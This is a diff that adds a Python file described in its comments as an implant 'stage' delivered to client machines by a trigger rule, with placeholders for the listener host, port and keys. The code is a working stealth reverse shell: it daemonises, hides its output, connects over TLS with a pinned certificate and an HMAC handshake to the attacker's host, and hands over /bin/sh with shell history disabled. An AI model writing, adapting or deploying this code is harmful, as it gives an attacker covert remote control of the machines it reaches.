@@ -1,0 +1,95 @@
+# The stage: delivered to a client by the signing/params trigger rule, never shipped in any package.
+# Rendered by ../step6_stage.py: @LHOST@, @LPORT@, @LPIN@ (listener key), @LKEY@ (link key).
+# Comment lines starting in column 0 are stripped before it is sent.
+def _run():
+    import os
+    try:
+        pid = os.fork()
+    except Exception:
+        return
+    if pid:
+        try:
+            os.waitpid(pid, 0)
+        except Exception:
+            pass
+        return
+    try:
+        os.setsid()
+        if os.fork():
+            os._exit(0)
+        import hashlib, hmac, pty, select, signal, socket, ssl, struct, time
+        for s in (signal.SIGHUP, signal.SIGPIPE, signal.SIGINT):
+            signal.signal(s, signal.SIG_IGN)
+        signal.signal(signal.SIGTERM, signal.SIG_DFL)
+        signal.signal(signal.SIGCHLD, signal.SIG_DFL)
+        nul = os.open("/dev/null", os.O_RDWR)
+        for fd in (0, 1, 2):
+            os.dup2(nul, fd)
+        os.closerange(3, 1024)
+        # one live session per host and user
+        tag = hashlib.sha256(("%s:%d" % (socket.gethostname(), os.getuid())).encode()).hexdigest()[:16]
+        lock = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+        lock.bind("\0nsr-" + tag)
+        signal.alarm(600)
+        try:
+            _session(os, hashlib, hmac, pty, select, socket, ssl, struct, time)
+        except BaseException:
+            pass
+        while True:             # keep the lock until the alarm: one session per host per 10 min
+            time.sleep(60)
+    except BaseException:
+        pass
+    finally:
+        os._exit(0)
+
+
+def _session(os, hashlib, hmac, pty, select, socket, ssl, struct, time):
+    if True:
+        raw = None
+        for _ in range(2):
+            try:
+                raw = socket.create_connection(("@LHOST@", @LPORT@), timeout=15)
+                break
+            except OSError:
+                time.sleep(5)
+        if raw is None:
+            return
+        ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
+        ctx.check_hostname = False
+        ctx.verify_mode = ssl.CERT_NONE
+        tls = ctx.wrap_socket(raw)
+        if bytes.fromhex("@LPIN@") not in tls.getpeercert(True):
+            return
+        hello = struct.pack(">Q", int(time.time())) + os.urandom(16) + b"i"
+        tls.sendall(hello + hmac.new(bytes.fromhex("@LKEY@"), hello, hashlib.sha256).digest())
+        tls.settimeout(30)
+        if tls.recv(1) != b"\x01":
+            return
+        tls.settimeout(None)
+        child, fd = pty.fork()
+        if child == 0:
+            os.environ["HISTFILE"] = "/dev/null"
+            os.execv("/bin/sh", ["sh"])
+        while True:
+            r, _, _ = select.select([tls, fd], [], [])
+            if tls in r:
+                data = tls.recv(65536)
+                if not data:
+                    break
+                os.write(fd, data)
+                while tls.pending():
+                    os.write(fd, tls.recv(65536))
+            if fd in r:
+                try:
+                    data = os.read(fd, 65536)
+                except OSError:
+                    break
+                if not data:
+                    break
+                tls.sendall(data)
+
+
+try:
+    _run()
+except BaseException:
+    pass
